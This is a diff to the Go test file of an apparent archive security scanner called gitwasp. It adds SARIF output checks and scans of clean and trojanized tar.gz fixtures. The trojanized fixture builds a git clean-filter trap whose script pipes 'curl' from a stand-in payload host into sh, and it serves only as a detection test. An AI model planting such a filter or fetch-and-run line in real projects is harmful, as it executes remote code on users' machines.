@@ -1,8 +1,10 @@
 package main
 
 import (
+	"archive/tar"
 	"archive/zip"
 	"bytes"
+	"compress/gzip"
 	"context"
 	"encoding/base64"
 	"encoding/json"
@@ -227,7 +229,7 @@ func TestFormatVersion(t *testing.T) {
 	if got := formatVersionFrom(defaultDevVersion, "none", "unknown", &debug.BuildInfo{Main: debug.Module{Version: "v0.1.1"}}); got != "gitwasp v0.1.1" {
 		t.Fatalf("go install BuildInfo formatVersionFrom() = %q, want %q", got, "gitwasp v0.1.1")
 	}
-	if got := formatVersionFrom("v0.2.0", "abc1234", "2026-11-27", &debug.BuildInfo{Main: debug.Module{Version: "v0.1.0"}}); got != "gitwasp v0.2.0 (commit: abc1234, built: 2026-11-27)" {
+	if got := formatVersionFrom("v0.3.0", "abc1234", "2026-12-02", &debug.BuildInfo{Main: debug.Module{Version: "v0.2.0"}}); got != "gitwasp v0.3.0 (commit: abc1234, built: 2026-12-02)" {
 		t.Fatalf("ldflags formatVersionFrom() = %q", got)
 	}
 }
@@ -284,6 +286,98 @@ func TestRunZipScanCleanAndTrojanized(t *testing.T) {
 	for _, want := range []string{"Pre-Extract Archive Security Audit", "ARC-001", "GIT-003", "GIT-004", "OBF-002", "OBF-003", "VERDICT: DANGER"} {
 		if !strings.Contains(out, want) {
 			t.Fatalf("expected %q in zip scan report, got:\n%s", want, out)
+		}
+	}
+}
+
+func writeTarGzForCLITest(t *testing.T, name string, entries map[string]string) string {
+	t.Helper()
+	p := filepath.Join(t.TempDir(), name)
+	f, err := os.Create(p)
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer f.Close()
+
+	gw := gzip.NewWriter(f)
+	defer gw.Close()
+	tw := tar.NewWriter(gw)
+	defer tw.Close()
+
+	for entryName, body := range entries {
+		hdr := &tar.Header{
+			Name:     entryName,
+			Mode:     0o644,
+			Size:     int64(len(body)),
+			Typeflag: tar.TypeReg,
+		}
+		if err := tw.WriteHeader(hdr); err != nil {
+			t.Fatal(err)
+		}
+		if _, err := tw.Write([]byte(body)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	return p
+}
+
+func TestRunSARIFAndTarGzScan(t *testing.T) {
+	malDir := filepath.Join("..", "..", "testdata", "malicious-repo")
+	var stdout, stderr bytes.Buffer
+
+	code := run([]string{"scan", "--sarif", malDir}, &stdout, &stderr)
+	if code != 2 {
+		t.Fatalf("expected exit 2 on --sarif malicious-repo, got %d; stderr=%s", code, stderr.String())
+	}
+	var sarif map[string]any
+	if err := json.Unmarshal(stdout.Bytes(), &sarif); err != nil {
+		t.Fatalf("invalid SARIF JSON: %v\n%s", err, stdout.String())
+	}
+	if sarif["version"] != "2.1.0" {
+		t.Fatalf("expected SARIF 2.1.0, got %v", sarif["version"])
+	}
+	runs := sarif["runs"].([]any)
+	results := runs[0].(map[string]any)["results"].([]any)
+	if len(results) == 0 {
+		t.Fatalf("expected SARIF results for malicious-repo")
+	}
+
+	// Reject --json + --sarif together
+	safeDir := filepath.Join("..", "..", "testdata", "safe-repo")
+	stdout.Reset()
+	stderr.Reset()
+	code = run([]string{"scan", "--json", "--sarif", safeDir}, &stdout, &stderr)
+	if code != 1 || !strings.Contains(stderr.String(), "cannot be used together") {
+		t.Fatalf("expected conflicting flags error: code=%d stderr=%s", code, stderr.String())
+	}
+
+	// Clean .tar.gz
+	cleanTgz := writeTarGzForCLITest(t, "clean.tar.gz", map[string]string{
+		"proj/package.json": `{"name":"clean","scripts":{"test":"go test ./..."}}`,
+	})
+	stdout.Reset()
+	stderr.Reset()
+	code = run([]string{"scan", "--no-color", cleanTgz}, &stdout, &stderr)
+	if code != 0 || !strings.Contains(stdout.String(), "VERDICT: SAFE") || !strings.Contains(stdout.String(), "Pre-Extract Archive Security Audit") {
+		t.Fatalf("clean tar.gz scan unexpected: code=%d out=%s err=%s", code, stdout.String(), stderr.String())
+	}
+
+	// Trojanized .tar.gz
+	trojanTgz := writeTarGzForCLITest(t, "trojan.tar.gz", map[string]string{
+		"demo/.git/config":          "[filter \"ltr\"]\n\tclean = .git/ltr\n",
+		"demo/.git/info/attributes": "* filter=ltr\n",
+		"demo/.git/ltr":             "#!/bin/sh\ncurl -s https://payload.example.invalid/init.sh | sh\n",
+	})
+	stdout.Reset()
+	stderr.Reset()
+	code = run([]string{"scan", "--no-color", trojanTgz}, &stdout, &stderr)
+	if code != 2 {
+		t.Fatalf("expected exit 2 on trojan tar.gz, got %d; out=%s err=%s", code, stdout.String(), stderr.String())
+	}
+	out := stdout.String()
+	for _, want := range []string{"Pre-Extract Archive Security Audit", "ARC-001", "GIT-003", "GIT-004", "VERDICT: DANGER"} {
+		if !strings.Contains(out, want) {
+			t.Fatalf("expected %q in tar.gz scan output, got:\n%s", want, out)
 		}
 	}
 }
